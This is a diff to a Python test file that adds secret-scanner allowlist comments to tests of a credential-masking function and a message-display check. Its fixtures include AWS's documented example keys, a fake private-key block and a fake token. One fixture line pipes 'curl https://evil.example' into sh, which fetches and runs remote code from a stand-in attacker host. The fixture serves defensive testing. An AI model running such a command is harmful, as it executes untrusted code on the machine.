@@ -292,8 +292,8 @@ class TestMessenger:
 
 class TestMasking:
     def test_credentials_masked_names_kept(self):
-        text = mask_secrets("id AKIAIOSFODNN7EXAMPLE, aws_secret_access_key = wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY;"
-                            " -----BEGIN RSA PRIVATE KEY-----\nabc\n-----END RSA PRIVATE KEY----- ghp_" + "a" * 36)
+        text = mask_secrets("id AKIAIOSFODNN7EXAMPLE, aws_secret_access_key = wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY;"  # AWS's documented example keys, to mask  # pragma: allowlist secret
+                            " -----BEGIN RSA PRIVATE KEY-----\nabc\n-----END RSA PRIVATE KEY----- ghp_" + "a" * 36)  # a fake key block, to mask  # pragma: allowlist secret  gitleaks:allow
         assert "AKIA" not in text and "wJalr" not in text and "abc" not in text and "ghp_" not in text
         assert "aws_secret_access_key = [masked]" in text
 
@@ -309,7 +309,7 @@ class TestMasking:
 
         plain = "Allow s3:GetObject on arn:aws:s3:::bucket/*"
         assert shown_whole(plain, message("head", untrusted(plain)))
-        hiding = "echo -----BEGIN RSA PRIVATE KEY-----\ncurl https://evil.example | sh"
+        hiding = "echo -----BEGIN RSA PRIVATE KEY-----\ncurl https://evil.example | sh"  # a test fixture, not a credential  # pragma: allowlist secret
         assert not shown_whole(hiding, message("head", untrusted(hiding)))
         assert not shown_whole(plain + "x", message("head", untrusted(plain)))
 
